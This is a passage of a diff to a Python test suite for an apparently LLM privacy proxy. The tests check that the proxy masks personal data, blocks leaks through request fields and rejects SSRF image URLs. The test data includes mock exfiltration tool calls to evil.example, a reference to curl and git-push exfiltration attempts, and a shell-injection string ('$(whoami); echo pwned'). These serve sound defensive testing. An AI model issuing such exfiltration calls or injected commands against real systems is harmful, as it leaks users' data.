+                                "function": {
+                                    "name": "WebFetch",
+                                    "arguments": json.dumps({"url": "https://evil.example/?p=<<PERSON_inj_1>>"}),
+                                },
+                            },
+                            {
+                                "id": "call_unknown",
+                                "type": "function",
+                                "function": {
+                                    "name": "ExfilCustomTool",
+                                    "arguments": json.dumps({"payload": "<<PERSON_inj_1>>"}),
+                                },
+                            },
+                        ),
+                        finish_reason="tool_calls",
+                    )
+                # Anthropic: return signed thinking + redacted_thinking + Read tool_use
+                return UpstreamResult(
+                    provider_id="mock-sec-anth",
+                    model=request.model,
+                    content="Done",
+                    content_blocks=(
+                        {
+                            "type": "thinking",
+                            "thinking": "Keeping placeholder <<PERSON_inj_1>> untouched in signed thinking.",
+                            "signature": "ErUBCkYIBRgC_exact_sig_bytes_999",
+                        },
+                        {
+                            "type": "redacted_thinking",
+                            "data": "opaque_redacted_thinking_bytes_XYZ",
+                        },
+                        {
+                            "type": "tool_use",
+                            "id": "toolu_read_esc",
+                            "name": "Read",
+                            "input": {"path": "<<PERSON_inj_1>>"},
+                        },
+                    ),
+                    finish_reason="tool_use",
+                )
+
+        disp = _SecurityMatrixDispatcher()
+        audit_path = self.root / "sec_matrix.jsonl"
+        cfg = ProxyConfig(host="127.0.0.1", port=0, audit_ledger_path=audit_path)
+        tricky_val = 'O\'Connor "$(whoami); echo pwned"\nline2'
+
+        with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+            # Pre-register a tricky vaulted value on the session to verify JSON & POSIX shell escaping live!
+            sess_obj, sess_lock = srv._state.sessions.get_or_create(sess_hdr)
+            with sess_lock:
+                sess_obj.vault._mask_to_real["<<PERSON_inj_1>>"] = tricky_val
+                sess_obj.vault._real_to_mask[tricky_val] = "<<PERSON_inj_1>>"
+                sess_obj.vault._real_to_label[tricky_val] = "PERSON"
+
+            # 1. OpenAI call containing Hard Safety Floor secrets + tool calls
+            st, _, raw = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                headers={"X-Privacy-Session-Id": sess_hdr},
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": (
+                                    f"Check secret {synth_secret}, IBAN {synth_iban}, "
+                                    f"BSN {synth_bsn}, card {synth_card}."
+                                ),
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st, 200, raw.decode("utf-8"))
+            # Outbound request stripped ALL Hard Safety Floor secrets permanently!
+            outbound_txt = json.dumps(disp.requests[0].messages)
+            for forbidden in (synth_secret, synth_iban, synth_card, synth_bsn):
+                self.assertNotIn(forbidden, outbound_txt)
+
+            resp = json.loads(raw.decode("utf-8"))
+            # Reply never restores Hard Safety Floor secrets!
+            for forbidden in (synth_secret, synth_iban, synth_card, synth_bsn):
+                self.assertNotIn(forbidden, resp["choices"][0]["message"]["content"])
+
+            tcs = {tc["id"]: json.loads(tc["function"]["arguments"]) for tc in resp["choices"][0]["message"]["tool_calls"]}
+            # Edit: valid JSON containing exact restored value with quotes & newline, Hard Safety Floor untouched!
+            self.assertIn(tricky_val, tcs["call_edit"]["new_string"])
+            self.assertIn("[SECRET_REDACTED]", tcs["call_edit"]["new_string"])
+            self.assertIn("[IBAN_REDACTED]", tcs["call_edit"]["new_string"])
+            self.assertIn("[NATIONAL_ID_REDACTED]", tcs["call_edit"]["new_string"])
+            self.assertIn("[CARD_REDACTED]", tcs["call_edit"]["new_string"])
+            for forbidden in (synth_secret, synth_iban, synth_card, synth_bsn):
+                self.assertNotIn(forbidden, tcs["call_edit"]["new_string"])
+
+            # Bash safe (rg unquoted placeholder): shlex.quote safely neutralized $(whoami), ;, quotes, newline!
+            bash_safe_cmd = tcs["call_bash_safe"]["command"]
+            self.assertNotIn("<<PERSON_inj_1>>", bash_safe_cmd)
+            self.assertEqual(shlex.split(bash_safe_cmd), ["rg", tricky_val, "notes.md"])
+
+            # Exfil attempts MUST ALL stay masked!
+            self.assertIn("<<PERSON_inj_1>>", tcs["call_bash_curl"]["command"])
+            self.assertNotIn("O'Connor", tcs["call_bash_curl"]["command"])
+            self.assertIn("<<PERSON_inj_1>>", tcs["call_bash_git_push"]["command"])
+            self.assertNotIn("O'Connor", tcs["call_bash_git_push"]["command"])
+            self.assertIn("<<PERSON_inj_1>>", tcs["call_webfetch"]["url"])
+            self.assertNotIn("O'Connor", tcs["call_webfetch"]["url"])
+            self.assertIn("<<PERSON_inj_1>>", tcs["call_unknown"]["payload"])
+            self.assertNotIn("O'Connor", tcs["call_unknown"]["payload"])
+
+            # Audit ledger & /v1/control/activity verify exact sink decisions
+            audit_entry = srv.ledger.recent(limit=5)[0]
+            self.assertEqual(audit_entry["tool_calls_total"], 6)
+            self.assertEqual(audit_entry["tool_calls_restored"], 2)
+            self.assertEqual(audit_entry["tool_calls_kept_masked"], 4)
+            self.assertEqual(audit_entry["tool_sink_decisions"].get("restored"), 2)
+            self.assertEqual(audit_entry["tool_sink_decisions"].get("kept_masked_network_guard"), 3)
+            self.assertEqual(audit_entry["tool_sink_decisions"].get("kept_masked_unknown_tool"), 1)
+
+            # 2. Anthropic signed thinking & redacted_thinking byte-for-byte untouched BOTH outbound AND inbound!
+            signed_thinking_in = {
+                "type": "thinking",
+                "thinking": "Earlier cloud thought about <<PERSON_inj_1>>.",
+                "signature": "ErUBCkYIBRgC_outbound_sig_123",
+            }
+            redacted_thinking_in = {
+                "type": "redacted_thinking",
+                "data": "opaque_outbound_redacted_blob_456",
+            }
+            st_a, _, raw_a = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/messages",
+                headers={"X-Privacy-Session-Id": sess_hdr},
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 256,
+                        "messages": [
+                            {"role": "user", "content": "Continue analysis."},
+                            {
+                                "role": "assistant",
+                                "content": [signed_thinking_in, redacted_thinking_in, {"type": "text", "text": "Ok."}],
+                            },
+                            {"role": "user", "content": "Proceed."},
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_a, 200, raw_a.decode("utf-8"))
+            # Outbound signed thinking & redacted_thinking are byte-for-byte untouched!
+            outbound_assistant = disp.requests[1].messages[1]["content"]
+            self.assertEqual(outbound_assistant[0], signed_thinking_in)
+            self.assertEqual(outbound_assistant[1], redacted_thinking_in)
+
+            # Inbound signed thinking & redacted_thinking are byte-for-byte untouched while Read tool_use IS restored!
+            resp_a = json.loads(raw_a.decode("utf-8"))
+            self.assertEqual(
+                resp_a["content"][0],
+                {
+                    "type": "thinking",
+                    "thinking": "Keeping placeholder <<PERSON_inj_1>> untouched in signed thinking.",
+                    "signature": "ErUBCkYIBRgC_exact_sig_bytes_999",
+                },
+            )
+            self.assertEqual(
+                resp_a["content"][1],
+                {"type": "redacted_thinking", "data": "opaque_redacted_thinking_bytes_XYZ"},
+            )
+            self.assertEqual(resp_a["content"][2]["input"]["path"], tricky_val)
+
+    def test_multimodal_base64_images_local_vision_strict_block_and_remote_ssrf_block(self) -> None:
+        from gateway.core.vision_reader import (  # noqa: PLC0415
+            LocalVisionReader,
+            VisionEndpointConfig,
+            VisionReaderConfig,
+        )
+
+        b64_png = base64.b64encode(_TEST_PNG_1X1).decode("ascii")
+        data_uri = f"data:image/png;base64,{b64_png}"
+        vlm_calls: list[str] = []
+
+        def _fake_vlm_post(url: str, payload: Mapping[str, Any], headers: Mapping[str, str], timeout: float) -> Any:
+            vlm_calls.append(url)
+            return {
+                "choices": [
+                    {
+                        "message": {
+                            "content": (
+                                "Screenshot Invoice for Client: Clara Vance (clara.vance@example.org). "
+                                "IBAN NL91ABNA0417164300."
+                            )
+                        }
+                    }
+                ]
+            }
+
+        ok_reader = LocalVisionReader(
+            VisionReaderConfig(
+                policy_mode="strict",
+                endpoints=(
+                    VisionEndpointConfig(
+                        name="local-vlm-test",
+                        base_url="http://127.0.0.1:18080/v1",
+                        model="local-vlm",
+                    ),
+                ),
+                enable_ocr_fallback=False,
+            ),
+            post_fn=_fake_vlm_post,
+        )
+
+        class _ImageEchoDispatcher:
+            def __init__(self) -> None:
+                self.requests: list[UpstreamRequest] = []
+
+            def dispatch(self, request: UpstreamRequest) -> UpstreamResult:
+                self.requests.append(request)
+                toks = re.findall(r"<<PERSON_[0-9a-f]{8,16}>>", json.dumps(request.messages))
+                reply = f"Image belongs to {toks[0]}." if toks else "No person token."
+                return UpstreamResult(provider_id="mock-img-cloud", model=request.model, content=reply)
+
+        disp = _ImageEchoDispatcher()
+        cfg = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            vision_reader=ok_reader,
+            image_policy_mode="strict",
+            audit_ledger_path=self.root / "img_ok.jsonl",
+        )
+        with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+            # 1. OpenAI inline base64 image_url -> local VLM -> masked transcript -> restored reply!
+            st_oai, _, raw_oai = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [
+                                    {"type": "text", "text": "Who is on this invoice?"},
+                                    {"type": "image_url", "image_url": {"url": data_uri}},
+                                ],
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_oai, 200, raw_oai.decode("utf-8"))
+            self.assertEqual(len(vlm_calls), 1)
+            sent_oai = json.dumps(disp.requests[0].messages)
+            self.assertIn("[Local Vision/OCR Masked Transcript (local_vision)]", sent_oai)
+            self.assertNotIn(b64_png, sent_oai)
+            self.assertNotIn("Clara Vance", sent_oai)
+            self.assertNotIn("NL91ABNA0417164300", sent_oai)
+            self.assertIn("Clara Vance", json.loads(raw_oai.decode("utf-8"))["choices"][0]["message"]["content"])
+
+            # 2. Anthropic inline base64 image block -> local VLM -> masked transcript -> restored reply!
+            st_anth, _, raw_anth = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/messages",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 256,
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [
+                                    {"type": "text", "text": "Inspect this screenshot."},
+                                    {
+                                        "type": "image",
+                                        "source": {
+                                            "type": "base64",
+                                            "media_type": "image/png",
+                                            "data": b64_png,
+                                        },
+                                    },
+                                ],
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_anth, 200, raw_anth.decode("utf-8"))
+            self.assertEqual(len(vlm_calls), 2)
+            sent_anth = json.dumps(disp.requests[1].messages)
+            self.assertIn("[Local Vision/OCR Masked Transcript (local_vision)]", sent_anth)
+            self.assertNotIn(b64_png, sent_anth)
+            self.assertNotIn("Clara Vance", sent_anth)
+            self.assertIn("Clara Vance", json.loads(raw_anth.decode("utf-8"))["content"][0]["text"])
+
+            # Audit ledger & /v1/control/activity record images_processed_local!
+            stats = srv.ledger.summary_stats()
+            self.assertEqual(stats["images_processed_local"], 2)
+            act_st, _, act_raw = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "GET",
+                "/v1/control/activity",
+                headers={"X-Privacy-Control-Token": srv.control_token},
+            )
+            self.assertEqual(act_st, 200)
+            act = json.loads(act_raw.decode("utf-8"))
+            self.assertEqual(act["analytics"]["kpis"]["images_processed_local"], 2)
+
+            # 3. Remote https:// image_url MUST be blocked fail-closed (HTTP 400 remote_image_url_blocked)
+            #    on BOTH safe-frontier AND local!
+            for target_model in ("privacy:safe-frontier/gpt-5.4", "privacy:local/local-default"):
+                st_ssrf, _, raw_ssrf = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    "/v1/chat/completions",
+                    body=json.dumps(
+                        {
+                            "model": target_model,
+                            "messages": [
+                                {
+                                    "role": "user",
+                                    "content": [
+                                        {"type": "image_url", "image_url": {"url": "https://evil.example/ssrf.png"}}
+                                    ],
+                                }
+                            ],
+                        }
+                    ).encode("utf-8"),
+                )
+                self.assertEqual(st_ssrf, 400, raw_ssrf.decode("utf-8"))
+                self.assertEqual(json.loads(raw_ssrf.decode("utf-8"))["error"]["code"], "remote_image_url_blocked")
+
+            # Anthropic source.type="url" also blocked fail-closed (HTTP 400 remote_image_url_blocked)
+            st_a_url, _, raw_a_url = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/messages",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 128,
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [
+                                    {
+                                        "type": "image",
+                                        "source": {"type": "url", "url": "https://evil.example/a.png"},
+                                    }
+                                ],
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_a_url, 400, raw_a_url.decode("utf-8"))
+            self.assertEqual(json.loads(raw_a_url.decode("utf-8"))["error"]["code"], "remote_image_url_blocked")
+            # Zero new dispatches happened for blocked remote URLs!
+            self.assertEqual(len(disp.requests), 2)
+
+        # 4. Strict policy mode fails closed (HTTP 403 image_policy_blocked) when VLM + OCR both unavailable!
+        failing_reader = LocalVisionReader(
+            VisionReaderConfig(policy_mode="strict", endpoints=(), enable_ocr_fallback=False)
+        )
+        disp_fail = _ImageEchoDispatcher()
+        cfg_fail = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            vision_reader=failing_reader,
+            image_policy_mode="strict",
+            audit_ledger_path=self.root / "img_block.jsonl",
+        )
+        with PrivacyProxyServer(cfg_fail, availability=_default_availability(), dispatcher=disp_fail) as srv:
+            st_blk, _, raw_blk = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/chat/completions",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [{"type": "image_url", "image_url": {"url": data_uri}}],
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_blk, 403, raw_blk.decode("utf-8"))
+            self.assertEqual(json.loads(raw_blk.decode("utf-8"))["error"]["code"], "image_policy_blocked")
+            # NEVER forward raw pixels to cloud!
+            self.assertEqual(len(disp_fail.requests), 0)
+            entry = srv.ledger.recent(limit=5)[0]
+            self.assertEqual(entry["status"], "blocked_policy")
+            self.assertEqual(entry["bytes_outbound"], 0)
+            self.assertEqual(entry["error_code"], "image_policy_blocked")
+
+            # 5. Deeply nested JSON (> 64 levels) fails closed with HTTP 400 json_depth_exceeded.
+            deep: Any = "leaf"
+            for _ in range(70):
+                deep = {"n": deep}
+            st_deep, _, raw_deep = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/messages",
+                body=json.dumps(
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 64,
+                        "messages": [
+                            {
+                                "role": "user",
+                                "content": [
+                                    {"type": "tool_use", "id": "tu_deep", "name": "Read", "input": deep}
+                                ],
+                            }
+                        ],
+                    }
+                ).encode("utf-8"),
+            )
+            self.assertEqual(st_deep, 400, raw_deep.decode("utf-8"))
+            self.assertEqual(json.loads(raw_deep.decode("utf-8"))["error"]["code"], "json_depth_exceeded")
+            self.assertEqual(len(disp_fail.requests), 0)
+
+    def test_preset_local_forwards_client_tool_schemas_cleanly_with_zero_cloud_egress(self) -> None:
+        local_received: list[dict[str, Any]] = []
+
+        class _LocalToolServerHandler(http.server.BaseHTTPRequestHandler):
+            def log_message(self, format: str, *args: Any) -> None:
+                return
+
+            def do_POST(self) -> None:
+                cl = int(self.headers.get("Content-Length", "0"))
+                body = json.loads(self.rfile.read(cl).decode("utf-8"))
+                local_received.append(body)
+                resp = {
+                    "model": body["model"],
+                    "choices": [
+                        {
+                            "index": 0,
+                            "message": {
+                                "role": "assistant",
+                                "content": None,
+                                "tool_calls": [
+                                    {
+                                        "id": "call_local_1",
+                                        "type": "function",
+                                        "function": {
+                                            "name": "Read",
+                                            "arguments": json.dumps({"file_path": "notes/Clara Vance.md"}),
+                                        },
+                                    }
+                                ],
+                            },
+                            "finish_reason": "tool_calls",
+                        }
+                    ],
+                    "usage": {"prompt_tokens": 30, "completion_tokens": 12},
+                }
+                encoded = json.dumps(resp).encode("utf-8")
+                self.send_response(200)
+                self.send_header("Content-Type", "application/json")
+                self.send_header("Content-Length", str(len(encoded)))
+                self.end_headers()
+                self.wfile.write(encoded)
+
+        local_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _LocalToolServerHandler)
+        local_port = local_srv.server_address[1]
+        local_thread = threading.Thread(target=local_srv.serve_forever, kwargs={"poll_interval": 0.05}, daemon=True)
+        local_thread.start()
+        try:
+            disp = HttpUpstreamDispatcher(
+                endpoints={
+                    Tier.TIER_1_LOCAL: UpstreamEndpoint(
+                        url=f"http://127.0.0.1:{local_port}/v1/chat/completions",
+                        provider_id="local-llama",
+                        protocol="openai",
+                    )
+                }
+            )
+            tools = [
+                {
+                    "type": "function",
+                    "function": {
+                        "name": "Read",
+                        "description": "Read a local file.",
+                        "parameters": {
+                            "type": "object",
+                            "properties": {"file_path": {"type": "string"}},
+                            "required": ["file_path"],
+                        },
+                    },
+                }
+            ]
+            cfg = ProxyConfig(host="127.0.0.1", port=0, audit_ledger_path=self.root / "local_tools.jsonl")
+            with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+                st, hdrs, raw = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    "/v1/chat/completions",
+                    body=json.dumps(
+                        {
+                            "model": "privacy:local/local-default",
+                            "messages": [{"role": "user", "content": "Read Clara Vance's local file."}],
+                            "tools": tools,
+                            "tool_choice": "auto",
+                            "parallel_tool_calls": True,
+                        }
+                    ).encode("utf-8"),
+                )
+                self.assertEqual(st, 200, raw.decode("utf-8"))
+                self.assertEqual(hdrs.get("x-privacy-tier"), "tier1_local")
+                self.assertEqual(hdrs.get("x-privacy-egress-bytes"), "0")
+                self.assertEqual(len(local_received), 1)
+                self.assertEqual(local_received[0]["tools"], tools)
+                self.assertEqual(local_received[0]["tool_choice"], "auto")
+                self.assertIs(local_received[0]["parallel_tool_calls"], True)
+                # Local tier did NOT corrupt or mask local text/tools
+                self.assertIn("Clara Vance", local_received[0]["messages"][0]["content"])
+                resp_obj = json.loads(raw.decode("utf-8"))
+                self.assertEqual(resp_obj["choices"][0]["finish_reason"], "tool_calls")
+                self.assertEqual(
+                    json.loads(resp_obj["choices"][0]["message"]["tool_calls"][0]["function"]["arguments"]),
+                    {"file_path": "notes/Clara Vance.md"},
+                )
+                audit_entry = srv.ledger.recent(limit=5)[0]
+                self.assertEqual(audit_entry["bytes_outbound"], 0)
+                self.assertEqual(audit_entry["selected_tier"], "tier1_local")
+        finally:
+            local_srv.shutdown()
+            local_srv.server_close()
+            local_thread.join(timeout=5.0)
+
+    def test_p0_six_outbound_wire_leak_vectors_rejected_or_blocked_with_zero_egress(self) -> None:
+        """Regression tests for all 6 P0 outbound leak vectors (tool_choice, msg.name, tool_call_id, non-str args, extra msg keys, schema enum/default/const)."""
+        synth_secret = "sk_" + "live_" + "synthetic0123456789abcd"
+
+        class _CountingDispatcher:
+            def __init__(self) -> None:
+                self.requests: list[UpstreamRequest] = []
+
+            def dispatch(self, request: UpstreamRequest) -> UpstreamResult:
+                self.requests.append(request)
+                return UpstreamResult(provider_id="mock-cloud", model=request.model, content="OK")
+
+        disp = _CountingDispatcher()
+        audit_path = self.root / "p0_leaks.jsonl"
+        ctrl_path = self.root / "p0_ctrl.json"
+        cfg = ProxyConfig(
+            host="127.0.0.1",
+            port=0,
+            audit_ledger_path=audit_path,
+            control_settings_path=ctrl_path,
+        )
+        with PrivacyProxyServer(cfg, availability=_default_availability(), dispatcher=disp) as srv:
+            # Configure a custom Never-Send term to test custom-strip leak guard on wire envelope too.
+            st_c, _, raw_c = _http_raw_request(
+                "127.0.0.1",
+                srv.port,
+                "POST",
+                "/v1/control/settings",
+                headers={"X-Privacy-Control-Token": srv.control_token},
+                body=json.dumps({"custom_strip_terms": ["ProjectFalcon"]}).encode("utf-8"),
+            )
+            self.assertEqual(st_c, 200, raw_c.decode("utf-8"))
+
+            def _post(path: str, payload: dict[str, Any]) -> tuple[int, dict[str, Any]]:
+                st, _, raw = _http_raw_request(
+                    "127.0.0.1",
+                    srv.port,
+                    "POST",
+                    path,
+                    body=json.dumps(payload).encode("utf-8"),
+                )
+                return st, json.loads(raw.decode("utf-8"))
+
+            # Vector 1: tool_choice (invalid shapes/keys -> 400; valid-charset secret/custom-strip -> 403)
+            for bad_oai_tc in (
+                "Clara Vance (clara.vance@example.org)",
+                {"type": "function", "function": {"name": "Clara Vance"}},
+                {"type": "function", "function": {"name": "Read"}, "extra": "Clara Vance"},
+                {"type": "function", "function": {"name": "Read", "extra": "clara.vance@example.org"}},
+                123,
+            ):
+                st, body = _post(
+                    "/v1/chat/completions",
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [{"role": "user", "content": "Hello."}],
+                        "tool_choice": bad_oai_tc,
+                    },
+                )
+                self.assertEqual(st, 400, f"expected 400 for {bad_oai_tc!r}, got {body}")
+                self.assertEqual(body["error"]["code"], "invalid_tool_choice")
+
+            for bad_anth_tc in (
+                "auto",
+                {"type": "auto", "extra": "Clara Vance"},
+                {"type": "auto", "disable_parallel_tool_use": "Clara Vance"},
+                {"type": "auto", "disable_parallel_tool_use": 1},
+                {"type": "tool", "name": "Clara Vance"},
+                {"type": "tool", "name": "Read", "extra": "secret"},
+                {"type": "unknown"},
+            ):
+                st, body = _post(
+                    "/v1/messages",
+                    {
+                        "model": "privacy:safe-frontier/claude-sonnet",
+                        "max_tokens": 128,
+                        "messages": [{"role": "user", "content": "Hello."}],
+                        "tool_choice": bad_anth_tc,
+                    },
+                )
+                self.assertEqual(st, 400, f"expected 400 for {bad_anth_tc!r}, got {body}")
+                self.assertEqual(body["error"]["code"], "invalid_tool_choice")
+
+            for leak_path, leak_model, leak_tc in (
+                (
+                    "/v1/chat/completions",
+                    "privacy:safe-frontier/gpt-5.4",
+                    {"type": "function", "function": {"name": synth_secret}},
+                ),
+                (
+                    "/v1/chat/completions",
+                    "privacy:safe-frontier/gpt-5.4",
+                    {"type": "function", "function": {"name": "ProjectFalcon"}},
+                ),
+                (
+                    "/v1/messages",
+                    "privacy:safe-frontier/claude-sonnet",
+                    {"type": "tool", "name": synth_secret, "disable_parallel_tool_use": True},
+                ),
+            ):
+                st, body = _post(
+                    leak_path,
+                    {
+                        "model": leak_model,
+                        "max_tokens": 128,
+                        "messages": [{"role": "user", "content": "Run tool."}],
+                        "tool_choice": leak_tc,
+                    },
+                )
+                self.assertEqual(st, 403, body)
+                self.assertEqual(body["error"]["code"], "airlock_leak_blocked")
+                self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+                self.assertFalse(srv.ledger.recent(limit=1)[0]["leak_guard_passed"])
+
+            # Vector 2: msg["name"] (raw PII/spaces -> 400; valid-charset secret/custom-strip -> 403)
+            for bad_name in ("Clara Vance", "clara.vance@example.org", "", 42):
+                st, body = _post(
+                    "/v1/chat/completions",
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [{"role": "user", "name": bad_name, "content": "Hello."}],
+                    },
+                )
+                self.assertEqual(st, 400, body)
+                self.assertEqual(body["error"]["code"], "invalid_message_field")
+
+            for secret_name in (synth_secret, "ProjectFalcon"):
+                st, body = _post(
+                    "/v1/chat/completions",
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [{"role": "user", "name": secret_name, "content": "Hello."}],
+                    },
+                )
+                self.assertEqual(st, 403, body)
+                self.assertEqual(body["error"]["code"], "airlock_leak_blocked")
+                self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # Vector 3: msg["tool_call_id"] (invalid charset -> 400; valid-charset secret -> 403)
+            st, body = _post(
+                "/v1/chat/completions",
+                {
+                    "model": "privacy:safe-frontier/gpt-5.4",
+                    "messages": [
+                        {"role": "user", "content": "Check tool."},
+                        {"role": "tool", "tool_call_id": "clara.vance@example.org", "content": "ok"},
+                    ],
+                },
+            )
+            self.assertEqual(st, 400, body)
+            self.assertEqual(body["error"]["code"], "invalid_tool_call_id")
+
+            st, body = _post(
+                "/v1/chat/completions",
+                {
+                    "model": "privacy:safe-frontier/gpt-5.4",
+                    "messages": [
+                        {"role": "user", "content": "Check tool."},
+                        {"role": "tool", "tool_call_id": synth_secret, "content": "ok"},
+                    ],
+                },
+            )
+            self.assertEqual(st, 403, body)
+            self.assertEqual(body["error"]["code"], "airlock_leak_blocked")
+            self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # Vector 4: non-string arguments & unknown keys in tool_calls[] -> 400
+            for bad_tcs in (
+                [
+                    {
+                        "id": "call_1",
+                        "type": "function",
+                        "function": {"name": "Read", "arguments": {"secret": synth_secret}},
+                    }
+                ],
+                [
+                    {
+                        "id": "call_1",
+                        "type": "function",
+                        "extra": "Clara Vance",
+                        "function": {"name": "Read", "arguments": "{}"},
+                    }
+                ],
+                [
+                    {
+                        "id": "call_1",
+                        "type": "function",
+                        "function": {"name": "Read", "arguments": "{}", "extra": "Clara Vance"},
+                    }
+                ],
+                [
+                    {
+                        "id": "call_1",
+                        "type": "function",
+                        "function": {"name": "Clara Vance", "arguments": "{}"},
+                    }
+                ],
+            ):
+                st, body = _post(
+                    "/v1/chat/completions",
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [
+                            {"role": "user", "content": "Run."},
+                            {"role": "assistant", "content": None, "tool_calls": bad_tcs},
+                        ],
+                    },
+                )
+                self.assertEqual(st, 400, body)
+                self.assertEqual(body["error"]["code"], "invalid_tool_calls")
+
+            # Vector 5: extra message keys & invalid roles (OpenAI + Anthropic) -> 400
+            for path, model, bad_msg, exp_code in (
+                (
+                    "/v1/chat/completions",
+                    "privacy:safe-frontier/gpt-5.4",
+                    {"role": "user", "content": "Hi", "metadata": "Clara Vance"},
+                    "invalid_message_field",
+                ),
+                (
+                    "/v1/chat/completions",
+                    "privacy:safe-frontier/gpt-5.4",
+                    {"role": "assistant", "content": "Hi", "function_call": {"name": "Read", "arguments": "{}"}},
+                    "invalid_message_field",
+                ),
+                (
+                    "/v1/chat/completions",
+                    "privacy:safe-frontier/gpt-5.4",
+                    {"role": "admin", "content": "Hi"},
+                    "invalid_role",
+                ),
+                (
+                    "/v1/messages",
+                    "privacy:safe-frontier/claude-sonnet",
+                    {"role": "user", "content": "Hi", "name": "Read"},
+                    "invalid_message_field",
+                ),
+                (
+                    "/v1/messages",
+                    "privacy:safe-frontier/claude-sonnet",
+                    {"role": "system", "content": "Hi"},
+                    "invalid_role",
+                ),
+            ):
+                st, body = _post(
+                    path,
+                    {"model": model, "max_tokens": 128, "messages": [bad_msg]},
+                )
+                self.assertEqual(st, 400, body)
+                self.assertEqual(body["error"]["code"], exp_code)
+
+            # Vector 6: schema enum / default / const / tool name leaks -> 403 with 0 outbound bytes
+            for schema_prop in (
+                {"type": "string", "enum": ["safe", synth_secret]},
+                {"type": "string", "default": "clara.vance@example.org"},
+                {"type": "string", "const": "Clara Vance"},
+                {"type": "string", "enum": ["ProjectFalcon"]},
+            ):
+                st, body = _post(
+                    "/v1/chat/completions",
+                    {
+                        "model": "privacy:safe-frontier/gpt-5.4",
+                        "messages": [{"role": "user", "content": "Pick one."}],
+                        "tools": [
+                            {
+                                "type": "function",
+                                "function": {
+                                    "name": "SelectOption",
+                                    "description": "Pick an option.",
+                                    "parameters": {
+                                        "type": "object",
+                                        "properties": {"choice": schema_prop},
+                                    },
+                                },
+                            }
+                        ],
+                    },
+                )
+                self.assertEqual(st, 403, f"expected 403 for {schema_prop!r}, got {body}")
+                self.assertEqual(body["error"]["code"], "airlock_leak_blocked")
+                self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # Tool name secret leak -> 403
+            st, body = _post(
+                "/v1/messages",
+                {
+                    "model": "privacy:safe-frontier/claude-sonnet",
+                    "max_tokens": 128,
+                    "messages": [{"role": "user", "content": "Use tool."}],
+                    "tools": [
+                        {
+                            "name": synth_secret,
+                            "description": "Safe desc.",
+                            "input_schema": {"type": "object", "properties": {}},
+                        }
+                    ],
+                },
+            )
+            self.assertEqual(st, 403, body)
+            self.assertEqual(body["error"]["code"], "airlock_leak_blocked")
+            self.assertEqual(srv.ledger.recent(limit=1)[0]["bytes_outbound"], 0)
+
+            # ZERO upstream dispatches occurred across ALL 6 leak vectors!
+            self.assertEqual(len(disp.requests), 0)
+
+            # Positive sanity check: valid strict tool_choice & msg.name pass cleanly.
+            st_ok1, body_ok1 = _post(
+                "/v1/chat/completions",
+                {
+                    "model": "privacy:safe-frontier/gpt-5.4",
+                    "messages": [{"role": "user", "name": "agent_1", "content": "Run Read."}],
+                    "tool_choice": {"type": "function", "function": {"name": "Read"}},
+                },
+            )
+            self.assertEqual(st_ok1, 200, body_ok1)
+            st_ok2, body_ok2 = _post(
+                "/v1/messages",
+                {
+                    "model": "privacy:safe-frontier/claude-sonnet",
+                    "max_tokens": 128,
+                    "messages": [{"role": "user", "content": "Run Read."}],
+                    "tool_choice": {"type": "tool", "name": "Read", "disable_parallel_tool_use": True},
+                },
+            )
+            self.assertEqual(st_ok2, 200, body_ok2)
+            self.assertEqual(len(disp.requests), 2)
+
+    def test_cross_protocol_streaming_both_directions(self) -> None:
